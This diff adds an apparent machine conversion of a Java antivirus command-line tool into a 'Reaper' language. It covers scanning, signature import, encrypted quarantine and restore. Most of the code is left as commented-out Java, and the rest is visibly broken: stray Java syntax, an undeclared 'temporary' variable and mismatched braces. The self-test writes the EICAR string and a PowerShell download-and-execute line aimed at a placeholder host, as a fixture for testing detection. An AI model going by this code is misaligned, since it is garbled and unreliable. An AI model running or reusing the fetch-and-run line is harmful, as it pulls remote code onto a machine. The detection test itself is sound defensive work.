@@ -1,0 +1,261 @@
+# Converted from Java: apps/beelzebub-av/src/main/java/ai/dak/beelzebub/Main.java
+# Target language: Reaper (.rpr)
+
+# java: package ai.dak.beelzebub;
+
+# java: import java.io.IOException;
+# java: import java.nio.file.Files;
+# java: import java.nio.file.Path;
+# java: import java.security.MessageDigest;
+# java: import java.util.Comparator;
+# java: import java.util.HexFormat;
+# java: import java.util.List;
+# java: import java.util.Locale;
+# java: import java.util.concurrent.atomic.AtomicBoolean;
+
+# java: public final class Main {
+    # java: private static final String VERSION = "1.1.0";
+
+    # java: private Main() { }
+
+    craft main(args) {
+        # java: try {
+            # java: int status = run(args);
+            # java: if (status != 0) System.exit(status);
+        # java: } catch (IOException | IllegalArgumentException failure) {
+            # java: System.err.println("BAV: " + safeMessage(failure));
+            # java: System.exit(2);
+        # java: } catch (Exception failure) {
+            # java: System.err.println("BAV: unexpected failure: " + safeMessage(failure));
+            # java: System.exit(2);
+        }
+    }
+
+    craft run(args) {
+        # java: if (args.length == 0) {
+            # java: BeelzebubAV.open();
+            yield 0
+        }
+
+        yield switch (args[0]) {
+            # java: case "--help", "-h", "help" -> { requireCount(args, 1); printHelp(); yield 0; }
+            # java: case "--version", "version" -> { requireCount(args, 1); System.out.println("BAV " + VERSION + " (Java 17)"); yield 0; }
+            # java: case "--self-test" -> { requireCount(args, 1); selfTest(); yield 0; }
+            # java: case "--scan" -> scanCommand(args);
+            # java: case "--import-signatures" -> importCommand(args);
+            # java: case "--quarantine" -> quarantineCommand(args);
+            # java: case "--quarantine-list" -> listQuarantineCommand(args);
+            # java: case "--restore" -> restoreCommand(args);
+            # java: default -> throw new IllegalArgumentException("unknown command '" + args[0] + "'; run --help");
+        # java: };
+    }
+
+    craft scanCommand(args) {
+        # java: requireCount(args, 2);
+        # java: Path target = Path.of(args[1]);
+        # java: ScanResult result = new ScannerEngine(new SignatureCatalog())
+                # java: .scan(target, new AtomicBoolean(), null);
+        emit json(result)
+        # java: if (result.failures() > 0 || result.cancelled() || result.skipped() > 0) return 2;
+        yield result.threatsFound() > 0 ? 1 : 0
+    }
+
+    craft importCommand(args) {
+        # java: requireCount(args, 2);
+        # java: SignatureCatalog catalog = new SignatureCatalog();
+        # java: int imported = catalog.importFile(Path.of(args[1]));
+        emit "{\"schema\":\"bav.signature-import.v1\",\"imported\":" + imported
+                # java: + ",\"active_indicators\":" + catalog.size()
+                # java: + ",\"feed_integrity\":\"unsigned-local-import\"}");
+        yield 0
+    }
+
+    craft quarantineCommand(args) {
+        # java: requireCount(args, 2);
+        # java: QuarantineService.Entry entry = new QuarantineService().quarantine(Path.of(args[1]));
+        emit "{\"schema\":\"bav.quarantine-entry.v1\",\"id\":\""
+                # java: + escape(entry.id()) + "\",\"name\":\"" + escape(entry.name())
+                # java: + "\",\"sha256\":\"" + escape(entry.sha256())
+                # java: + "\",\"size\":" + entry.size() + ",\"encrypted\":true}");
+        yield 0
+    }
+
+    craft listQuarantineCommand(args) {
+        # java: requireCount(args, 1);
+        # java: List<QuarantineService.Entry> entries = new QuarantineService().list();
+        # java: StringBuilder output = new StringBuilder("{\"schema\":\"bav.quarantine-list.v1\",\"entries\":[");
+        # java: for (int index = 0; index < entries.size(); index++) {
+            # java: QuarantineService.Entry entry = entries.get(index);
+            # java: if (index > 0) output.append(',');
+            # java: output.append("{\"id\":\"").append(escape(entry.id()))
+                    # java: .append("\",\"name\":\"").append(escape(entry.name()))
+                    # java: .append("\",\"sha256\":\"").append(escape(entry.sha256()))
+                    # java: .append("\",\"size\":").append(entry.size()).append('}');
+        }
+        emit output.append("]}")
+        yield 0
+    }
+
+    craft restoreCommand(args) {
+        # java: requireCount(args, 2);
+        # java: Path restored = new QuarantineService().restore(args[1]);
+        emit "{\"schema\":\"bav.quarantine-restore.v1\",\"restored\":true,\"path\":\""
+                # java: + escape(restored.toString()) + "\"}");
+        yield 0
+    }
+
+    craft requireCount(args, count) {
+        # java: if (args.length != count) throw new IllegalArgumentException("invalid argument count; run --help");
+    }
+
+    craft safeMessage(failure) {
+        # java: String message = failure.getMessage();
+        yield message == nothing || message.isBlank() ? failure.getClass().getSimpleName() : message
+    }
+
+    craft printHelp() {
+        emit """
+                # java: BAV — DAK endpoint security engine (Java 17)
+
+                # java: Usage:
+                  # java: java -jar beelzebub-av.jar                 Open the desktop UI
+                  # java: java -jar beelzebub-av.jar --version       Print engine version
+                  # java: java -jar beelzebub-av.jar --scan DIR      Scan a directory (JSON report)
+                  # java: java -jar beelzebub-av.jar --import-signatures FILE
+                                                            # java: Import an unsigned local feed
+                  # java: java -jar beelzebub-av.jar --quarantine FILE
+                                                            # java: Encrypt and quarantine one file
+                  # java: java -jar beelzebub-av.jar --quarantine-list
+                                                            # java: List encrypted quarantine entries
+                  # java: java -jar beelzebub-av.jar --restore UUID  Restore one entry without overwrite
+                  # java: java -jar beelzebub-av.jar --self-test     Run the base engine self-test
+                  # java: java -jar beelzebub-av.jar --help         Show this help
+
+                # java: Feed formats:
+                  # java: SHA256|HIGH|label
+                  # java: SHA256|CRITICAL|label
+                  # java: hex:HEX_BYTES|HIGH|label
+                  # java: hex:HEX_BYTES|CRITICAL|label
+
+                # java: Exact byte patterns are 2–128 bytes. Local feeds are unsigned.
+                # java: Exit status: 0=clear/success, 1=scan findings, 2=incomplete/error.
+                # java: """);
+    }
+
+    craft escape(value) {
+        # java: StringBuilder out = new StringBuilder(value.length() + 16);
+        # java: for (int index = 0; index < value.length(); index++) {
+            # java: char ch = value.charAt(index);
+            # java: switch (ch) {
+                # java: case '\\' -> out.append("\\\\");
+                # java: case '"' -> out.append("\\\"");
+                # java: case '\b' -> out.append("\\b");
+                # java: case '\f' -> out.append("\\f");
+                # java: case '\n' -> out.append("\\n");
+                # java: case '\r' -> out.append("\\r");
+                # java: case '\t' -> out.append("\\t");
+                # java: default -> {
+                    # java: if (ch < 0x20) out.append(String.format(Locale.ROOT, "\\u%04x", (int) ch));
+                    # java: else out.append(ch);
+                }
+            }
+        }
+        yield out.toString()
+    }
+
+    craft json(result) {
+        # java: StringBuilder output = new StringBuilder("{\"schema\":\"bav.endpoint.scan-report.v1\",\"engine_version\":\"")
+                # java: .append(VERSION).append("\",\"target\":\"").append(escape(result.target().toString()))
+                # java: .append("\",\"files_scanned\":").append(result.filesScanned())
+                # java: .append(",\"bytes_scanned\":").append(result.bytesScanned())
+                # java: .append(",\"skipped\":").append(result.skipped())
+                # java: .append(",\"failures\":").append(result.failures())
+                # java: .append(",\"cancelled\":").append(result.cancelled())
+                # java: .append(",\"duration_ms\":").append(result.duration().toMillis())
+                # java: .append(",\"coverage\":\"")
+                # java: .append(result.failures() > 0 || result.cancelled() || result.skipped() > 0 ? "incomplete" : "complete")
+                # java: .append("\",\"verdict\":\"")
+                # java: .append(result.threatsFound() > 0 ? "review" : "clear")
+                # java: .append("\",\"findings_count\":").append(result.findings().size())
+                # java: .append(",\"findings\":[");
+        # java: for (int index = 0; index < result.findings().size(); index++) {
+            # java: ScanResult.Finding finding = result.findings().get(index);
+            # java: if (index > 0) output.append(',');
+            # java: output.append("{\"path\":\"").append(escape(finding.path().toString()))
+                    # java: .append("\",\"sha256\":\"").append(finding.sha256())
+                    # java: .append("\",\"name\":\"").append(escape(finding.name()))
+                    # java: .append("\",\"severity\":\"").append(escape(finding.severity()))
+                    # java: .append("\",\"reason\":\"").append(escape(finding.reason()))
+                    # java: .append("\",\"size\":").append(finding.size()).append('}');
+        }
+        yield output.append("]}").toString()
+    }
+
+    craft selfTest() {
+        # java: Path temp = Files.createTempDirectory("beelzebub-self-test-");
+        # java: String previousData = System.getProperty("dak.beelzebub.data");
+        # java: System.setProperty("dak.beelzebub.data", temp.resolve("data").toString());
+        # java: try {
+            # java: String eicar = "X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*";
+            # java: Path test = temporary.resolve("eicar.com");
+            # java: Files.writeString(test, "x".repeat(65536) + eicar);
+            # java: ScannerEngine engine = new ScannerEngine(new SignatureCatalog());
+            # java: ScanResult.Finding finding = engine.scanFile(test);
+            # java: if (finding == null || !finding.name().equals("EICAR test file")) {
+                # java: throw new AssertionError("EICAR detector failed");
+            }
+
+            # java: Path script = temporary.resolve("dropper.ps1");
+            # java: Files.writeString(script, "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://invalid.local/x'); [Convert]::FromBase64String('AA==')");
+            # java: ScanResult.Finding heuristic = engine.scanFile(script);
+            # java: if (heuristic == null || !heuristic.severity().equals("SUSPICIOUS")) {
+                # java: throw new AssertionError("Script heuristic failed");
+            }
+
+            # java: Path known = temporary.resolve("known.bin");
+            # java: Files.writeString(known, "known-indicator-payload");
+            # java: String hash = HexFormat.of().formatHex(MessageDigest.getInstance("SHA-256").digest(Files.readAllBytes(known)));
+            # java: Path feed = temp.resolve("feed.txt"); Files.writeString(feed, hash + "|HIGH|Self-test indicator\n");
+            # java: SignatureCatalog imported = new SignatureCatalog(); imported.importFile(feed);
+            # java: if (!new ScannerEngine(imported).scanFile(known).name().equals("Self-test indicator")) throw new AssertionError("Signature import failed");
+            # java: try {
+                # java: Path link = temp.resolve("link");
+                # java: Files.createSymbolicLink(link, test);
+                # java: try {
+                    # java: engine.scanFile(link);
+                    # java: throw new AssertionError("Symlink target was accepted for scanning");
+                # java: } catch (java.io.IOException expected) {}
+            # java: } catch (UnsupportedOperationException | FileSystemException ignored) {}
+            # java: try {
+                # java: engine.scanFile(temp);
+                # java: throw new AssertionError("Directory was accepted as a file target");
+            # java: } catch (java.io.IOException expected) {}
+            # java: Path original = temp.resolve("restore-me.txt"); Files.writeString(original, "quarantine-test");
+            # java: QuarantineService service = new QuarantineService(); var entry = service.quarantine(original);
+            # java: if (Files.exists(original)) throw new AssertionError("Quarantine did not move file");
+            # java: if (!Files.readString(service.restore(entry.id())).equals("quarantine-test")) {
+                # java: throw new AssertionError("Quarantine restore failed");
+            }
+
+            # java: Path collision = temporary.resolve("collision.txt");
+            # java: Files.writeString(collision, "original");
+            # java: QuarantineService.Entry collisionEntry = service.quarantine(collision);
+            # java: Files.writeString(collision, "do-not-overwrite");
+            # java: try {
+                # java: service.restore(collisionEntry.id());
+                # java: throw new AssertionError("Restore overwrote an existing file");
+            # java: } catch (IOException expected) {
+                # java: if (!Files.readString(collision).equals("do-not-overwrite")) {
+                    # java: throw new AssertionError("Existing destination was modified");
+                }
+            }
+            emit "BAV endpoint self-test: PASS (EICAR, SHA-256, script heuristics, symlink policy, encrypted quarantine and restore)"
+        # java: } finally {
+            # java: if (previousData == null) System.clearProperty("dak.beelzebub.data");
+            # java: else System.setProperty("dak.beelzebub.data", previousData);
+            # java: try (var paths = Files.walk(temp)) {
+                # java: paths.sorted(Comparator.reverseOrder()).forEach(p -> { try { Files.deleteIfExists(p); } catch (Exception ignored) {} });
+            }
+        }
+    }
+}
